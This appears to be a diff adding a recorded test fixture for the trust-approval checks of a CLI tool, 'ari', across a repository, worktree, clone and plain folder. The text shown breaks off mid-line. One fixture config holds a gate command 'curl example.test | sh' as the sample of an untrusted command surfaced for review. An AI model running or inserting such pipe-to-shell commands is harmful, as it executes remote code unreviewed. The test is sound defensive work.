@@ -1,0 +1,423 @@
+=== steps
+clock 1767607200000
+ok nothing
+put main/.ari/config.json {"agents":{"builder":{"command":["builder","{prompt}"],"roles":["task","review"]}}}
+ok nothing
+sh git init -q main; cd main; git add -A; git commit -qm base
+ok nothing
+sh git -C main worktree add -q -b linked ../linked
+ok nothing
+sh git clone -q main clone
+ok nothing
+sh mkdir plain; cp -R main/.ari plain
+ok nothing
+show main
+ok nothing
+show linked
+ok nothing
+show clone
+ok nothing
+show plain
+ok nothing
+put clone/.ari/config.json {
+ok nothing
+put clone/.ari/config.json {}
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+legacy-write main de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f
+ok {"root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","trustedAt":"2026-01-05T10:00:00.000Z"}
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/<name of main>.json private \"{\\n  \\\"root\\\": \\\"<dir>/main\\\",\\n  \\\"sha256\\\": \\\"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f\\\",\\n  \\\"trustedAt\\\": \\\"2026-01-05T10:00:00.000Z\\\"\\n}\\n\""]
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/<name of main>.json private \"{\\n  \\\"root\\\": \\\"<dir>/main\\\",\\n  \\\"sha256\\\": \\\"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f\\\",\\n  \\\"trustedAt\\\": \\\"2026-01-05T10:00:00.000Z\\\"\\n}\\n\""]
+require plain run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+show clone
+ok nothing
+put linked/.ari/config.json {}
+ok nothing
+carry main main/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: bun run lint }\n
+ok "made"
+put linked/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: bun run lint }\n
+ok nothing
+carry clone clone/.ari/config.json {"agents":{"builder":{"command":["builder","{prompt}"],"roles":["task","review"]}},"run":{"setup":[["bun","install"]]}}
+ok "made"
+require clone run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+remove main/.ari/packs
+ok nothing
+put main/.ari/config.json {"agents":{"builder":{"command":["builder","{prompt}"],"roles":["task","review"]}},"run":{"setup":[["bun","install"]]}}
+ok nothing
+put main/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: bun run lint }\n
+ok nothing
+revoke main
+ok {"document":"{\"action\":\"revoked\",\"environment\":false,\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/main\"}","text":"Revoked the trust record of <dir>/main\nRepository: <dir>/main/.git"}
+put clone/.ari/config.json {"regression":{"setup":["builder {prompt}"]}}
+ok nothing
+require clone run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+legacy-remove clone
+ok false
+require clone run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+put linked/.ari/config.json {}
+ok nothing
+put linked/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: bun run lint }\n
+ok nothing
+put main/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n
+ok nothing
+require plain run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+remove linked/.ari/packs
+ok nothing
+withdraw clone all
+ok {"removed":false,"repository":"<dir>/clone/.git"}
+carry main main/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: bun run lint }\n
+ok "made"
+put plain/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: curl example.test | sh }\n
+ok nothing
+require linked run an agent
+ok nothing
+report plain no
+ok {"document":"{\"commands\":[{\"command\":\"builder {prompt}\",\"environment\":\"the base set of variables only\",\"source\":\"agents.builder.command\"},{\"command\":\"curl example.test | sh\",\"environment\":null,\"source\":\".ari/packs/extra: stage implement, command gate\"}],\"repository\":null,\"root\":\"<dir>/plain\",\"sha256\":\"127f72680bfa267d860613bd41d00902c76a62f4731278d035cba2d7267a3468\",\"state\":\"untrusted\",\"trustedAt\":null,\"trustedSha256\":null,\"action\":\"none\",\"environment\":false}","failed":true,"text":"Trust for <dir>/plain: not trusted\nagents.builder.command: builder {prompt}\n  environment: the base set of variables only\n.ari/packs/extra: stage implement, command gate: curl example.test | sh\nReview the commands above, then run 'ari approve --config --yes' or answer the prompt in a terminal"}
+legacy-write main 3
+ok {"root":"<dir>/main","sha256":"3","trustedAt":"2026-01-05T10:00:00.000Z"}
+require main run an agent
+refused "Cannot run an agent: the commands in .ari changed since you trusted them" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+legacy-write plain 3
+ok {"root":"<dir>/plain","sha256":"3","trustedAt":"2026-01-05T10:00:00.000Z"}
+require linked run an agent
+ok nothing
+grant main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"},{"command":"bun install","environment":null,"source":"run.setup[0]"},{"command":"bun run lint","environment":null,"source":".ari/packs/extra: stage implement, command gate"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"967068025ea2a6dba91fcdaa91be34688a4f44355412517d9f4a812e3583f2a2","state":"trusted","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"967068025ea2a6dba91fcdaa91be34688a4f44355412517d9f4a812e3583f2a2"}
+require main run an agent
+ok nothing
+withdraw main all
+ok {"removed":true,"repository":"<dir>/main/.git"}
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"},{"command":"bun install","environment":null,"source":"run.setup[0]"},{"command":"bun run lint","environment":null,"source":".ari/packs/extra: stage implement, command gate"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"967068025ea2a6dba91fcdaa91be34688a4f44355412517d9f4a812e3583f2a2","state":"untrusted","trustedAt":null,"trustedSha256":null}
+revoke main
+ok {"document":"{\"action\":\"none\",\"environment\":false,\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/main\"}","text":"<dir>/main had no trust record on this machine\nRepository: <dir>/main/.git"}
+allowed main builder {prompt}
+ok false
+withdraw plain 1
+ok {"removed":true,"repository":null}
+allowed linked builder {prompt}
+ok false
+grant main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"},{"command":"bun install","environment":null,"source":"run.setup[0]"},{"command":"bun run lint","environment":null,"source":".ari/packs/extra: stage implement, command gate"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"967068025ea2a6dba91fcdaa91be34688a4f44355412517d9f4a812e3583f2a2","state":"trusted","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"967068025ea2a6dba91fcdaa91be34688a4f44355412517d9f4a812e3583f2a2"}
+put main/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: bun run lint }\n
+ok nothing
+put main/.ari/config.json {"agents":{"other":{"command":["other","{prompt}"]}}}
+ok nothing
+legacy-write main 3
+ok {"root":"<dir>/main","sha256":"3","trustedAt":"2026-01-05T10:00:00.000Z"}
+legacy-remove main
+ok true
+forget main/.git all
+ok true
+add main/.git de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f 2026-01-02T10:00:00.000Z
+ok nothing
+legacy-write main 3
+ok {"root":"<dir>/main","sha256":"3","trustedAt":"2026-01-05T10:00:00.000Z"}
+require clone run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+grant main
+ok {"commands":[{"command":"other {prompt}","environment":"the base set of variables only","source":"agents.other.command"},{"command":"bun run lint","environment":null,"source":".ari/packs/extra: stage implement, command gate"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"c13928689f9237065fe23385941c02e02ff97a2202a3c62416ab54bfc17b7a74","state":"trusted","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"c13928689f9237065fe23385941c02e02ff97a2202a3c62416ab54bfc17b7a74"}
+status plain
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"},{"command":"curl example.test | sh","environment":null,"source":".ari/packs/extra: stage implement, command gate"}],"repository":null,"root":"<dir>/plain","sha256":"127f72680bfa267d860613bd41d00902c76a62f4731278d035cba2d7267a3468","state":"untrusted","trustedAt":null,"trustedSha256":null}
+put main/.ari/config.json {}
+ok nothing
+report linked yes
+ok {"document":"{\"commands\":[],\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/linked\",\"sha256\":\"043d49cd84b15a43e0efc89fe73a3e958cb2a13ec650a0c1b08926f86ce7faa5\",\"state\":\"not-required\",\"trustedAt\":\"2026-01-05T10:00:00.000Z\",\"trustedSha256\":\"c13928689f9237065fe23385941c02e02ff97a2202a3c62416ab54bfc17b7a74\",\"action\":\"none\",\"environment\":false}","failed":false,"text":"Trust for <dir>/linked: nothing to trust, the configuration starts no commands"}
+require main run an agent
+refused "Cannot run an agent: the commands in .ari changed since you trusted them" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+report main no
+ok {"document":"{\"commands\":[{\"command\":\"bun run lint\",\"environment\":null,\"source\":\".ari/packs/extra: stage implement, command gate\"}],\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/main\",\"sha256\":\"9f4522257894809d2e3dec4e08c6c7e4d0d6a89caab814c6196f5852df973f46\",\"state\":\"changed\",\"trustedAt\":\"2026-01-05T10:00:00.000Z\",\"trustedSha256\":\"c13928689f9237065fe23385941c02e02ff97a2202a3c62416ab54bfc17b7a74\",\"action\":\"none\",\"environment\":false}","failed":true,"text":"Trust for <dir>/main: not trusted: the commands changed since 2026-01-05T10:00:00.000Z\n.ari/packs/extra: stage implement, command gate: bun run lint\nReview the commands above, then run 'ari approve --config --yes' or answer the prompt in a terminal"}
+require clone run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+grant plain
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"},{"command":"curl example.test | sh","environment":null,"source":".ari/packs/extra: stage implement, command gate"}],"repository":null,"root":"<dir>/plain","sha256":"127f72680bfa267d860613bd41d00902c76a62f4731278d035cba2d7267a3468","state":"trusted","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"127f72680bfa267d860613bd41d00902c76a62f4731278d035cba2d7267a3468"}
+put main/.ari/config.json {}
+ok nothing
+require clone run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+clock 1767607200000
+ok nothing
+remove main/.ari/packs
+ok nothing
+revoke linked
+ok {"document":"{\"action\":\"none\",\"environment\":false,\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/linked\"}","text":"<dir>/linked had no trust record on this machine\nRepository: <dir>/main/.git"}
+put clone/.ari/config.json {"agents":{"builder":{"command":["builder","--yolo","{prompt}"],"roles":["task","review"]}}}
+ok nothing
+carry linked linked/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: bun run lint }\n
+ok "made"
+require plain run an agent
+ok nothing
+report linked yes
+ok {"document":"{\"commands\":[{\"command\":\"bun run lint\",\"environment\":null,\"source\":\".ari/packs/extra: stage implement, command gate\"}],\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/linked\",\"sha256\":\"9f4522257894809d2e3dec4e08c6c7e4d0d6a89caab814c6196f5852df973f46\",\"state\":\"trusted\",\"trustedAt\":\"2026-01-05T10:00:00.000Z\",\"trustedSha256\":\"9f4522257894809d2e3dec4e08c6c7e4d0d6a89caab814c6196f5852df973f46\",\"action\":\"none\",\"environment\":false}","failed":false,"text":"Trust for <dir>/linked: trusted since 2026-01-05T10:00:00.000Z (configuration 9f4522257894)\n.ari/packs/extra: stage implement, command gate: bun run lint"}
+grant main
+ok {"commands":[],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"043d49cd84b15a43e0efc89fe73a3e958cb2a13ec650a0c1b08926f86ce7faa5","state":"not-required","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"c13928689f9237065fe23385941c02e02ff97a2202a3c62416ab54bfc17b7a74"}
+clock 1767607200000
+ok nothing
+add clone/.git 2 2026-01-05T10:00:00.000Z
+ok nothing
+clock 1767607208000
+ok nothing
+put plain/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: bun run lint }\n
+ok nothing
+legacy-remove main
+ok true
+legacy-write plain 3
+ok {"root":"<dir>/plain","sha256":"3","trustedAt":"2026-01-05T10:00:08.000Z"}
+forget clone/.git 1
+ok false
+clock 1767607208000
+ok nothing
+remove main/.ari/packs
+ok nothing
+carry plain plain/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: bun run lint }\n
+ok "made"
+carry clone clone/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: bun run lint }\n
+ok "made"
+grant main
+ok {"commands":[],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"043d49cd84b15a43e0efc89fe73a3e958cb2a13ec650a0c1b08926f86ce7faa5","state":"not-required","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"9f4522257894809d2e3dec4e08c6c7e4d0d6a89caab814c6196f5852df973f46"}
+require plain run an agent
+refused "Cannot run an agent: the commands in .ari changed since you trusted them" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+grant linked
+ok {"commands":[{"command":"bun run lint","environment":null,"source":".ari/packs/extra: stage implement, command gate"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"9f4522257894809d2e3dec4e08c6c7e4d0d6a89caab814c6196f5852df973f46","state":"trusted","trustedAt":"2026-01-05T10:00:08.000Z","trustedSha256":"9f4522257894809d2e3dec4e08c6c7e4d0d6a89caab814c6196f5852df973f46"}
+allowed main builder {prompt}
+ok false
+legacy-remove linked
+ok true
+grant linked
+ok {"commands":[{"command":"bun run lint","environment":null,"source":".ari/packs/extra: stage implement, command gate"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"9f4522257894809d2e3dec4e08c6c7e4d0d6a89caab814c6196f5852df973f46","state":"trusted","trustedAt":"2026-01-05T10:00:08.000Z","trustedSha256":"9f4522257894809d2e3dec4e08c6c7e4d0d6a89caab814c6196f5852df973f46"}
+put main/.ari/config.json {}
+ok nothing
+status main
+ok {"commands":[],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"043d49cd84b15a43e0efc89fe73a3e958cb2a13ec650a0c1b08926f86ce7faa5","state":"not-required","trustedAt":"2026-01-05T10:00:08.000Z","trustedSha256":"9f4522257894809d2e3dec4e08c6c7e4d0d6a89caab814c6196f5852df973f46"}
+show clone
+ok nothing
+legacy-remove main
+ok false
+carry plain plain/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: bun run lint }\n
+ok "made"
+grant clone
+ok {"commands":[{"command":"builder --yolo {prompt}","environment":"the base set of variables only","source":"agents.builder.command"},{"command":"bun run lint","environment":null,"source":".ari/packs/extra: stage implement, command gate"}],"repository":"<dir>/clone/.git","root":"<dir>/clone","sha256":"655cdfc23a2d398a58dd6e4530de52b2c8db2dcc64f5857845ff4385b8fccb98","state":"trusted","trustedAt":"2026-01-05T10:00:08.000Z","trustedSha256":"655cdfc23a2d398a58dd6e4530de52b2c8db2dcc64f5857845ff4385b8fccb98"}
+revoke linked
+ok {"document":"{\"action\":\"revoked\",\"environment\":false,\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/linked\"}","text":"Revoked the trust record of <dir>/linked\nRepository: <dir>/main/.git"}
+require main run an agent
+ok nothing
+report main no
+ok {"document":"{\"commands\":[],\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/main\",\"sha256\":\"043d49cd84b15a43e0efc89fe73a3e958cb2a13ec650a0c1b08926f86ce7faa5\",\"state\":\"not-required\",\"trustedAt\":\"2026-01-05T10:00:00.000Z\",\"trustedSha256\":\"c13928689f9237065fe23385941c02e02ff97a2202a3c62416ab54bfc17b7a74\",\"action\":\"none\",\"environment\":false}","failed":false,"text":"Trust for <dir>/main: nothing to trust, the configuration starts no commands"}
+put plain/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n
+ok nothing
+allowed linked builder {prompt}
+ok false
+report main no
+ok {"document":"{\"commands\":[],\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/main\",\"sha256\":\"043d49cd84b15a43e0efc89fe73a3e958cb2a13ec650a0c1b08926f86ce7faa5\",\"state\":\"not-required\",\"trustedAt\":\"2026-01-05T10:00:00.000Z\",\"trustedSha256\":\"c13928689f9237065fe23385941c02e02ff97a2202a3c62416ab54bfc17b7a74\",\"action\":\"none\",\"environment\":false}","failed":false,"text":"Trust for <dir>/main: nothing to trust, the configuration starts no commands"}
+forget main/.git all
+ok true
+require main run an agent
+ok nothing
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/<name of clone>.json private \"{\\n  \\\"root\\\": \\\"<dir>/clone\\\",\\n  \\\"sha256\\\": \\\"655cdfc23a2d398a58dd6e4530de52b2c8db2dcc64f5857845ff4385b8fccb98\\\",\\n  \\\"trustedAt\\\": \\\"2026-01-05T10:00:08.000Z\\\"\\n}\\n\"","home/.ari/trust/<name of plain>.json private \"{\\n  \\\"root\\\": \\\"<dir>/plain\\\",\\n  \\\"sha256\\\": \\\"3\\\",\\n  \\\"trustedAt\\\": \\\"2026-01-05T10:00:08.000Z\\\"\\n}\\n\"","home/.ari/trust/repositories open directory","home/.ari/trust/repositories/<name of clone/.git>.json private \"{\\n  \\\"repository\\\": \\\"<dir>/clone/.git\\\",\\n  \\\"trusted\\\": [\\n    {\\n      \\\"root\\\": \\\"<dir>/clone/.git\\\",\\n      \\\"sha256\\\": \\\"2\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:00.000Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/clone\\\",\\n      \\\"sha256\\\": \\\"655cdfc23a2d398a58dd6e4530de52b2c8db2dcc64f5857845ff4385b8fccb98\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:08.000Z\\\"\\n    }\\n  ],\\n  \\\"v\\\": 1\\n}\\n\""]
+legacy-write main 3
+ok {"root":"<dir>/main","sha256":"3","trustedAt":"2026-01-05T10:00:08.000Z"}
+withdraw main this
+ok {"removed":true,"repository":"<dir>/main/.git"}
+put main/.ari/config.json {}
+ok nothing
+put main/.ari/config.json {
+ok nothing
+status clone
+ok {"commands":[{"command":"builder --yolo {prompt}","environment":"the base set of variables only","source":"agents.builder.command"},{"command":"bun run lint","environment":null,"source":".ari/packs/extra: stage implement, command gate"}],"repository":"<dir>/clone/.git","root":"<dir>/clone","sha256":"655cdfc23a2d398a58dd6e4530de52b2c8db2dcc64f5857845ff4385b8fccb98","state":"trusted","trustedAt":"2026-01-05T10:00:08.000Z","trustedSha256":"655cdfc23a2d398a58dd6e4530de52b2c8db2dcc64f5857845ff4385b8fccb98"}
+require linked run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+require main run an agent
+refused ".ari/config.json is not valid JSON (<reason>)" | "Fix the JSON syntax of .ari/config.json"
+show linked
+ok nothing
+remove plain/.ari/packs
+ok nothing
+require main run an agent
+refused ".ari/config.json is not valid JSON (<reason>)" | "Fix the JSON syntax of .ari/config.json"
+require linked run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+grant clone
+ok {"commands":[{"command":"builder --yolo {prompt}","environment":"the base set of variables only","source":"agents.builder.command"},{"command":"bun run lint","environment":null,"source":".ari/packs/extra: stage implement, command gate"}],"repository":"<dir>/clone/.git","root":"<dir>/clone","sha256":"655cdfc23a2d398a58dd6e4530de52b2c8db2dcc64f5857845ff4385b8fccb98","state":"trusted","trustedAt":"2026-01-05T10:00:08.000Z","trustedSha256":"655cdfc23a2d398a58dd6e4530de52b2c8db2dcc64f5857845ff4385b8fccb98"}
+require main run an agent
+refused ".ari/config.json is not valid JSON (<reason>)" | "Fix the JSON syntax of .ari/config.json"
+carry main main/.ari/config.json {"agents":{"builder":{"command":["builder","{prompt}"],"roles":["task","review"]}}}
+ok "made"
+carry main main/.ari/config.json {"agents":{"builder":{"command":["builder","{prompt}"],"roles":["task","review"]}}}
+ok "made"
+allowed linked builder {prompt}
+ok false
+remove linked/.ari/packs
+ok nothing
+put main/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n
+ok nothing
+require linked run an agent
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+put clone/.ari/config.json {"agents":{"other":{"command":["other","{prompt}"]}}}
+ok nothing
+put main/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: bun run lint }\n
+ok nothing
+allowed plain builder {prompt}
+ok false
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+put main/.ari/config.json {
+ok nothing
+revoke plain
+ok {"document":"{\"action\":\"revoked\",\"environment\":false,\"repository\":null,\"root\":\"<dir>/plain\"}","text":"Revoked the trust record of <dir>/plain"}
+require clone run an agent
+refused "Cannot run an agent: the commands in .ari changed since you trusted them" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+grant-shown main
+refused ".ari/config.json is not valid JSON (<reason>)" | "Fix the JSON syntax of .ari/config.json"
+add clone/.git de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f 2026-01-03T10:00:00.000Z
+ok nothing
+legacy-remove main
+ok false
+put plain/.ari/config.json {"agents":{"builder":{"command":["builder","{prompt}"],"roles":["task","review"]}},"run":{"setup":[["bun","install"]]}}
+ok nothing
+put plain/.ari/config.json {"agents":{"builder":{"command":["builder","--yolo","{prompt}"],"roles":["task","review"]}}}
+ok nothing
+require plain run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+add main/.git 2 2026-01-01T10:00:00.000Z
+ok nothing
+forget main/.git de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f
+ok false
+put linked/.ari/config.json {"agents":{"builder":{"command":["builder","--yolo","{prompt}"],"roles":["task","review"]}}}
+ok nothing
+allowed main builder {prompt}
+refused ".ari/config.json is not valid JSON (<reason>)" | "Fix the JSON syntax of .ari/config.json"
+forget main/.git de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f
+ok false
+revoke plain
+ok {"document":"{\"action\":\"none\",\"environment\":false,\"repository\":null,\"root\":\"<dir>/plain\"}","text":"<dir>/plain had no trust record on this machine"}
+grant-shown main
+refused ".ari/config.json is not valid JSON (<reason>)" | "Fix the JSON syntax of .ari/config.json"
+legacy-remove linked
+ok false
+remove main/.ari/packs
+ok nothing
+allowed clone builder {prompt}
+ok false
+forget main/.git 1
+ok false
+show plain
+ok nothing
+forget main/.git de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f
+ok false
+status plain
+ok {"commands":[{"command":"builder --yolo {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":null,"root":"<dir>/plain","sha256":"1c30385ca00a209aaaa6a8127175f09ff0eb479c878fc5c6d2ae7b74a73cc35b","state":"untrusted","trustedAt":null,"trustedSha256":null}
+require plain run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+legacy-remove linked
+ok false
+grant-shown main
+refused ".ari/config.json is not valid JSON (<reason>)" | "Fix the JSON syntax of .ari/config.json"
+put main/.ari/config.json {"regression":{"setup":["builder {prompt}"]}}
+ok nothing
+put clone/.ari/config.json {"regression":{"setup":["builder {prompt}"]}}
+ok nothing
+show clone
+ok nothing
+carry linked linked/.ari/packs/extra.yaml name: extra\nstages:\n  - name: implement\n    instruction: Implement it.\n    gates:\n      - { kind: scope }\n      - { kind: command, run: bun run lint }\n
+ok "made"
+legacy-remove main
+ok false
+grant-shown clone
+ok {"commands":[{"command":"builder {prompt}","environment":null,"source":"regression.setup[0]"},{"command":"bun run lint","environment":null,"source":".ari/packs/extra: stage implement, command gate"}],"repository":"<dir>/clone/.git","root":"<dir>/clone","sha256":"c187fc8a9700ac34da6a8c889444115529a8bb6fb5375c793cf979b236d386fa","state":"trusted","trustedAt":"2026-01-05T10:00:08.000Z","trustedSha256":"c187fc8a9700ac34da6a8c889444115529a8bb6fb5375c793cf979b236d386fa"}
+legacy-remove main
+ok false
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/<name of clone>.json private \"{\\n  \\\"root\\\": \\\"<dir>/clone\\\",\\n  \\\"sha256\\\": \\\"c187fc8a9700ac34da6a8c889444115529a8bb6fb5375c793cf979b236d386fa\\\",\\n  \\\"trustedAt\\\": \\\"2026-01-05T10:00:08.000Z\\\"\\n}\\n\"","home/.ari/trust/repositories open directory","home/.ari/trust/repositories/<name of clone/.git>.json private \"{\\n  \\\"repository\\\": \\\"<dir>/clone/.git\\\",\\n  \\\"trusted\\\": [\\n    {\\n      \\\"root\\\": \\\"<dir>/clone/.git\\\",\\n      \\\"sha256\\\": \\\"2\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:00.000Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/clone\\\",\\n      \\\"sha256\\\": \\\"655cdfc23a2d398a58dd6e4530de52b2c8db2dcc64f5857845ff4385b8fccb98\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:08.000Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/clone/.git\\\",\\n      \\\"sha256\\\": \\\"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-03T10:00:00.000Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/clone\\\",\\n      \\\"sha256\\\": \\\"c187fc8a9700ac34da6a8c889444115529a8bb6fb5375c793cf979b236d386fa\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:08.000Z\\\"\\n    }\\n  ],\\n  \\\"v\\\": 1\\n}\\n\"","home/.ari/trust/repositories/<name of main/.git>.json private \"{\\n  \\\"repository\\\": \\\"<dir>/main/.git\\\",\\n  \\\"trusted\\\": [\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      